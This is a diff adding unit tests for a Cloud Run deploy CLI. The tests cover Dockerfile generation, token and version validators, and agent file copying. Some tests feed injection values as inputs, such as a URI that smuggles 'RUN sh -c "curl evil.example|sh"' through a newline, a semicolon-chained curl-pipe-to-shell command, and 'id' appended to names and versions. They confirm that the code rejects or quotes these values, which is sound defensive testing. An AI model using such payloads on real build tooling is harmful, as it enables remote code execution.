@@ -12,6 +12,10 @@ import {
   CreateDockerFileContentOptions,
   deployToCloudRun,
 } from '../../src/cli/deploy/cli_deploy_cloud_run.js';
+import {
+  assertSafeDockerfileToken,
+  assertSafeNpmVersion,
+} from '../../src/cli/deploy/deploy_utils.js';
 import {A2A_AUTH_TOKEN_ENV_VAR} from '../../src/server/adk_api_server.js';
 import {AgentLoader} from '../../src/utils/agent_loader.js';
 import {
@@ -118,6 +122,15 @@ describe('createDockerFileContent', () => {
     expect(content).not.toContain('--bundle=');
   });
 
+  it('should skip container compile/bundle when staging only compiled', () => {
+    const content = createDockerFileContent({
+      ...defaultOptions,
+      agentFileLoadOptions: {compile: true, bundle: false},
+    });
+    expect(content).toContain('--compile=false');
+    expect(content).toContain('--bundle=false');
+  });
+
   it('should use web command when withUi is true', () => {
     const content = createDockerFileContent({
       ...defaultOptions,
@@ -169,6 +182,15 @@ describe('createDockerFileContent', () => {
     }
   });
 
+  it('should reject memoryServiceUri containing a newline', () => {
+    expect(() =>
+      createDockerFileContent({
+        ...defaultOptions,
+        memoryServiceUri: 'rag://b\nRUN sh -c "curl evil.example|sh"\n#',
+      }),
+    ).toThrow(/Invalid memoryServiceUri/);
+  });
+
   it('should not echo a credentialed sessionServiceUri in the rejection message', () => {
     // The deploy commands log this Error's message, and a session service URI
     // carries its password in the userinfo, so the message must identify the
@@ -206,6 +228,16 @@ describe('createDockerFileContent', () => {
     );
     expect(content).toContain(
       "--artifact_service_uri='gs://bucket; curl evil.example | sh #'",
+    );
+  });
+
+  it('should shell-quote memoryServiceUri in the CMD line', () => {
+    const content = createDockerFileContent({
+      ...defaultOptions,
+      memoryServiceUri: 'rag://corpus; curl evil.example | sh #',
+    });
+    expect(content).toContain(
+      "--memory_service_uri='rag://corpus; curl evil.example | sh #'",
     );
   });
 
@@ -326,6 +358,55 @@ describe('createDockerFileContent', () => {
       ).toThrow(/Invalid adkVersion/);
     },
   );
+
+  it('should omit ENV GOOGLE_CLOUD_LOCATION when region is omitted', () => {
+    const content = createDockerFileContent({
+      ...defaultOptions,
+      region: undefined,
+    });
+    expect(content).toContain('ENV GOOGLE_CLOUD_PROJECT=test-project');
+    expect(content).not.toContain('GOOGLE_CLOUD_LOCATION');
+    expect(content).not.toContain('undefined');
+  });
+
+  it('should omit ENV GOOGLE_CLOUD_PROJECT when project is omitted', () => {
+    const content = createDockerFileContent({
+      ...defaultOptions,
+      project: undefined,
+    });
+    expect(content).toContain('ENV GOOGLE_CLOUD_LOCATION=us-central1');
+    expect(content).not.toContain('GOOGLE_CLOUD_PROJECT');
+    expect(content).not.toContain('undefined');
+  });
+});
+
+describe('assertSafeDockerfileToken and assertSafeNpmVersion', () => {
+  it('accepts valid Dockerfile tokens and rejects unsafe tokens', () => {
+    expect(() =>
+      assertSafeDockerfileToken('my-project.example_1', 'project'),
+    ).not.toThrow();
+    expect(() => assertSafeDockerfileToken('', 'project')).toThrow(
+      /Invalid project/,
+    );
+    expect(() => assertSafeDockerfileToken('a'.repeat(129), 'project')).toThrow(
+      /Invalid project/,
+    );
+    expect(() => assertSafeDockerfileToken('proj\nRUN id', 'project')).toThrow(
+      /Invalid project/,
+    );
+  });
+
+  it('accepts valid npm versions and rejects unsafe versions', () => {
+    expect(() => assertSafeNpmVersion('2.5.0-rc.1')).not.toThrow();
+    expect(() => assertSafeNpmVersion('^2.4.0')).not.toThrow();
+    expect(() => assertSafeNpmVersion('')).toThrow(/Invalid adkVersion/);
+    expect(() => assertSafeNpmVersion('a'.repeat(129))).toThrow(
+      /Invalid adkVersion/,
+    );
+    expect(() => assertSafeNpmVersion('1.0.0;id')).toThrow(
+      /Invalid adkVersion/,
+    );
+  });
 });
 
 describe('deployToCloudRun', () => {
@@ -340,8 +421,11 @@ describe('deployToCloudRun', () => {
     withUi: false,
     logLevel: 'info',
   };
+  let originalExitCode: typeof process.exitCode;
 
   beforeEach(() => {
+    originalExitCode = process.exitCode;
+    process.exitCode = undefined;
     vi.clearAllMocks();
     vi.spyOn(console, 'info').mockImplementation(() => {});
     vi.spyOn(console, 'error').mockImplementation(() => {});
@@ -389,8 +473,21 @@ describe('deployToCloudRun', () => {
   });
 
   afterEach(() => {
+    process.exitCode = originalExitCode;
     vi.restoreAllMocks();
   });
+
+  function mockAgentFiles(filePaths: Record<string, string>) {
+    (AgentLoader as Mock).mockImplementation(function () {
+      return {
+        listAgents: vi.fn().mockResolvedValue(Object.keys(filePaths)),
+        getAgentFile: vi.fn().mockImplementation(async (name: string) => ({
+          getFilePath: () => filePaths[name],
+        })),
+        disposeAll: vi.fn().mockResolvedValue(undefined),
+      };
+    });
+  }
 
   it('should deploy successfully with explicit options', async () => {
     await deployToCloudRun(defaultOptions);
@@ -412,6 +509,79 @@ describe('deployToCloudRun', () => {
       recursive: true,
       force: true,
     });
+    expect(process.exitCode).toBeUndefined();
+  });
+
+  it('should copy a single agent file directly into the app folder', async () => {
+    await deployToCloudRun(defaultOptions);
+
+    expect(fs.cp).toHaveBeenCalledWith(
+      'path/to/agent1.ts',
+      path.join('/tmp/test-deploy', 'agents', 'agent', 'agent1.ts'),
+    );
+  });
+
+  it('should copy each agent of a multi-agent directory into its own folder', async () => {
+    mockAgentFiles({
+      agent1: 'path/to/agent1/agent.cjs',
+      agent2: 'path/to/agent2/agent.cjs',
+    });
+
+    await deployToCloudRun(defaultOptions);
+
+    const appFolder = path.join('/tmp/test-deploy', 'agents', 'agent');
+    expect(fs.mkdir).toHaveBeenCalledWith(path.join(appFolder, 'agent1'), {
+      recursive: true,
+    });
+    expect(fs.mkdir).toHaveBeenCalledWith(path.join(appFolder, 'agent2'), {
+      recursive: true,
+    });
+    expect(fs.cp).toHaveBeenCalledWith(
+      'path/to/agent1/agent.cjs',
+      path.join(appFolder, 'agent1', 'agent.cjs'),
+    );
+    expect(fs.cp).toHaveBeenCalledWith(
+      'path/to/agent2/agent.cjs',
+      path.join(appFolder, 'agent2', 'agent.cjs'),
+    );
+  });
+
+  it('should rename flat multi-agent files to an agent entry file', async () => {
+    mockAgentFiles({
+      agent1: 'path/to/agent1.cjs',
+      agent2: 'path/to/agent2.cjs',
+    });
+
+    await deployToCloudRun(defaultOptions);
+
+    const appFolder = path.join('/tmp/test-deploy', 'agents', 'agent');
+    expect(fs.cp).toHaveBeenCalledWith(
+      'path/to/agent1.cjs',
+      path.join(appFolder, 'agent1', 'agent.cjs'),
+    );
+    expect(fs.cp).toHaveBeenCalledWith(
+      'path/to/agent2.cjs',
+      path.join(appFolder, 'agent2', 'agent.cjs'),
+    );
+  });
+
+  it('should keep app and index entry file names for multi-agent directories', async () => {
+    mockAgentFiles({
+      agent1: 'path/to/agent1/app.cjs',
+      agent2: 'path/to/agent2/index.mjs',
+    });
+
+    await deployToCloudRun(defaultOptions);
+
+    const appFolder = path.join('/tmp/test-deploy', 'agents', 'agent');
+    expect(fs.cp).toHaveBeenCalledWith(
+      'path/to/agent1/app.cjs',
+      path.join(appFolder, 'agent1', 'app.cjs'),
+    );
+    expect(fs.cp).toHaveBeenCalledWith(
+      'path/to/agent2/index.mjs',
+      path.join(appFolder, 'agent2', 'index.mjs'),
+    );
   });
 
   it('should resolve default project and region from gcloud if not provided', async () => {
@@ -463,6 +633,25 @@ describe('deployToCloudRun', () => {
     );
   });
 
+  it('should reject when gcloud config get-value project fails', async () => {
+    const optionsWithoutProject = {
+      ...defaultOptions,
+      project: '',
+    };
+
+    execMock.mockImplementation((cmd: string, callback: Callback) => {
+      if (cmd.includes('config get-value project')) {
+        callback(new Error('gcloud command failed'));
+      } else {
+        callback(null, {stdout: 'gcloud-region\n'});
+      }
+    });
+
+    await expect(deployToCloudRun(optionsWithoutProject)).rejects.toThrow(
+      'gcloud command failed',
+    );
+  });
+
   it('should create a private temp folder when none is supplied', async () => {
     const createdTempFolder = '/tmp/cloud_run_deploy_src-abc123';
     (createTempDir as Mock).mockResolvedValue(createdTempFolder);
@@ -501,6 +690,7 @@ describe('deployToCloudRun', () => {
       expect.stringContaining('No dependencies found in package.json'),
       expect.stringContaining('\x1b[0m'),
     );
+    expect(process.exitCode).toBe(1);
   });
 
   it('should throw error if required npm packages are missing in package.json', async () => {
@@ -520,6 +710,7 @@ describe('deployToCloudRun', () => {
       ),
       expect.stringContaining('\x1b[0m'),
     );
+    expect(process.exitCode).toBe(1);
   });
 
   it('should forward the A2A token to Cloud Run as an environment variable', async () => {
@@ -643,6 +834,25 @@ describe('deployToCloudRun', () => {
       expect.stringContaining('Command failed with exit code 1'),
       expect.stringContaining('\x1b[0m'),
     );
+    expect(process.exitCode).toBe(1);
+  });
+
+  it('should clean up temporary folder when gcloud deploy fails', async () => {
+    spawnMock.mockReturnValue({
+      on: vi.fn((event: string, cb: (code: number) => void) => {
+        if (event === 'close') {
+          process.nextTick(() => cb(1));
+        }
+      }),
+    });
+
+    await deployToCloudRun(defaultOptions);
+
+    expect(fs.rm).toHaveBeenCalledWith('/tmp/test-deploy', {
+      recursive: true,
+      force: true,
+    });
+    expect(process.exitCode).toBe(1);
   });
 
   describe('appName option', () => {
@@ -672,6 +882,18 @@ describe('deployToCloudRun', () => {
         expect.stringContaining(
           "--artifact_service_uri='gs://my-artifact-bucket' --session_service_uri='sqlite:///tmp/sessions.db'",
         ),
+      );
+    });
+
+    it('forwards memoryServiceUri into the generated Dockerfile CMD', async () => {
+      await deployToCloudRun({
+        ...defaultOptions,
+        memoryServiceUri: 'rag://my-corpus',
+      });
+
+      expect(saveToFile).toHaveBeenCalledWith(
+        path.join('/tmp/test-deploy', 'Dockerfile'),
+        expect.stringContaining("--memory_service_uri='rag://my-corpus'"),
       );
     });
   });
